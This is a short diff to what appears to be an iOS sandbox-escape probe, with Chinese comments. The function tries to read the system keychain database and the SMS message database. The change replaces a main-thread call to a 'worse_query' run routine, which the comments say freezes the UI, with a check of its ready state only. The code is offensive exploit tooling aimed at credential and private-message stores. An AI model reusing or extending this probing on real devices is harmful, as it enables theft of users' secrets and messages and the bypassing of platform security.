@@ -1939,15 +1939,13 @@ int sbx_vendor_escape_probe(void)
     vesc_try_read(@"keychain-2.db", @"/private/var/Keychains/keychain-2.db", 1);
     vesc_try_read(@"SMS/sms.db", @"/var/mobile/Library/SMS/sms.db", 2);
 
-    // ---- worse_query 就绪（必须在主线程）----
-    if (wqrun && wqready) {
+    // ---- worse_query 只查就绪，不调 run ----
+    // Step100 实证：run() 在主线程会永久阻塞，整个 UI 就冻在那里，后面所有块都不执行。
+    // 这里只读状态；run 留在 bootstrap 那条已知会卡的路径里，不重复踩。
+    if (wqready) {
         int rdy = wqready();
-        sbx_log(@"vesc: ready0=%d", rdy);
-        if (!rdy) {
-            int r = wqrun();
-            sbx_log(@"vesc: wq_run -> %d ready=%d", r, wqready());
-            kprobe_add(13, 1, 903, (uint64_t)r, (uint64_t)wqready(), "wq-run");
-        }
+        sbx_log(@"vesc: ready0=%d (run not called here)", rdy);
+        kprobe_add(13, rdy != 0, 903, (uint64_t)rdy, 0, "wq-ready");
     }
 
     // ---- 厂商沙盒逃逸 ----
